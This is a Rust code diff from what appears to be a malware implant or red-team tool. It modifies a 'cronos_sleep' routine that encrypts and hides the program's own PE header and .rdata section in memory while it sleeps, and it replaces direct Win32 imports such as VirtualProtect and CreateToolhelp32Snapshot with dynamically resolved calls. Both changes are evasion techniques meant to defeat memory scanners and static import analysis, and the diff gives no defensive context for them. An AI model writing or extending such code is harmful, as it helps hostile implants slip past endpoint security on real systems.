@@ -16,13 +16,11 @@ use windows_sys::Win32::System::Diagnostics::Debug::{
     IMAGE_FILE_HEADER, IMAGE_NT_HEADERS64, IMAGE_SECTION_HEADER,
 };
 use windows_sys::Win32::System::Diagnostics::ToolHelp::{
-    CreateToolhelp32Snapshot, TH32CS_SNAPTHREAD, THREADENTRY32, Thread32First, Thread32Next,
+    TH32CS_SNAPTHREAD, THREADENTRY32, Thread32First, Thread32Next,
 };
-use windows_sys::Win32::System::LibraryLoader::GetModuleHandleW;
 use windows_sys::Win32::System::Memory::{
     GetProcessHeap, HeapLock, HeapUnlock, HeapWalk, MEMORY_BASIC_INFORMATION,
-    PAGE_EXECUTE_READWRITE, PAGE_NOACCESS, PAGE_READWRITE, PROCESS_HEAP_ENTRY, VirtualProtect,
-    VirtualQuery,
+    PAGE_EXECUTE_READWRITE, PAGE_NOACCESS, PAGE_READWRITE, PROCESS_HEAP_ENTRY, VirtualQuery,
 };
 use windows_sys::Win32::System::SystemServices::{IMAGE_DOS_HEADER, PROCESS_HEAP_ENTRY_BUSY};
 use windows_sys::Win32::System::Threading::{
@@ -162,7 +160,7 @@ unsafe extern "system" fn encrypt_callback(param: *mut c_void, _fired_due_to_tim
     // ── PE header region ──────────────────────────────────────────────
     // The header page is typically PAGE_READONLY; we need RW to zero it.
     let mut old_header: u32 = 0;
-    let ok = VirtualProtect(
+    let ok = crate::dynapi::virtual_protect(
         ctx.base_ptr as *const c_void,
         ctx.header_backup_len,
         PAGE_EXECUTE_READWRITE,
@@ -176,7 +174,7 @@ unsafe extern "system" fn encrypt_callback(param: *mut c_void, _fired_due_to_tim
         header_slice.fill(0);
         if ctx.header_noaccess {
             let mut dummy: u32 = 0;
-            VirtualProtect(
+            crate::dynapi::virtual_protect(
                 ctx.base_ptr as *const c_void,
                 ctx.header_backup_len,
                 PAGE_NOACCESS,
@@ -188,7 +186,7 @@ unsafe extern "system" fn encrypt_callback(param: *mut c_void, _fired_due_to_tim
     // ── .rdata section ────────────────────────────────────────────────
     if ctx.rdata_size > 0 {
         let mut old_rdata: u32 = 0;
-        let ok = VirtualProtect(
+        let ok = crate::dynapi::virtual_protect(
             ctx.rdata_ptr as *const c_void,
             ctx.rdata_size,
             PAGE_READWRITE,
@@ -258,7 +256,12 @@ unsafe extern "system" fn decrypt_callback(param: *mut c_void, _fired_due_to_tim
             }
             // Restore the original section protection.
             let mut dummy: u32 = 0;
-            VirtualProtect(ctx.rdata_ptr as *const c_void, ctx.rdata_size, old_rdata, &mut dummy);
+            crate::dynapi::virtual_protect(
+                ctx.rdata_ptr as *const c_void,
+                ctx.rdata_size,
+                old_rdata,
+                &mut dummy,
+            );
         }
     }
 
@@ -268,7 +271,7 @@ unsafe extern "system" fn decrypt_callback(param: *mut c_void, _fired_due_to_tim
         if ctx.header_noaccess {
             // 加密回调把首页锁成 NOACCESS，写入备份前先改回可写。
             let mut dummy: u32 = 0;
-            VirtualProtect(
+            crate::dynapi::virtual_protect(
                 ctx.base_ptr as *const c_void,
                 ctx.header_backup_len,
                 PAGE_READWRITE,
@@ -280,7 +283,7 @@ unsafe extern "system" fn decrypt_callback(param: *mut c_void, _fired_due_to_tim
         header_slice.copy_from_slice(&ctx.header_backup[..ctx.header_backup_len]);
         // Restore the original header page protection.
         let mut dummy: u32 = 0;
-        VirtualProtect(
+        crate::dynapi::virtual_protect(
             ctx.base_ptr as *const c_void,
             ctx.header_backup_len,
             old_header,
@@ -401,7 +404,7 @@ unsafe fn collect_heap_entries(entries: &mut [HeapEntry; MAX_HEAP_ENTRIES]) -> u
 ///
 /// 只调用 Win32 快照 API，并在返回前关闭快照句柄。
 unsafe fn process_thread_count() -> u32 {
-    let snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+    let snapshot = crate::dynapi::create_toolhelp32_snapshot(TH32CS_SNAPTHREAD, 0);
     if snapshot.is_null() || snapshot == INVALID_HANDLE_VALUE {
         return u32::MAX;
     }
@@ -456,7 +459,7 @@ pub fn cronos_sleep(
     // INVALID_HANDLE_VALUE, which blocks until all callbacks complete).
     unsafe {
         // ── Locate the module image ───────────────────────────────────
-        let hmodule = GetModuleHandleW(std::ptr::null());
+        let hmodule = crate::dynapi::get_module_handle_w(std::ptr::null());
         if hmodule.is_null() {
             return Err(CronosError::GetModuleHandle);
         }
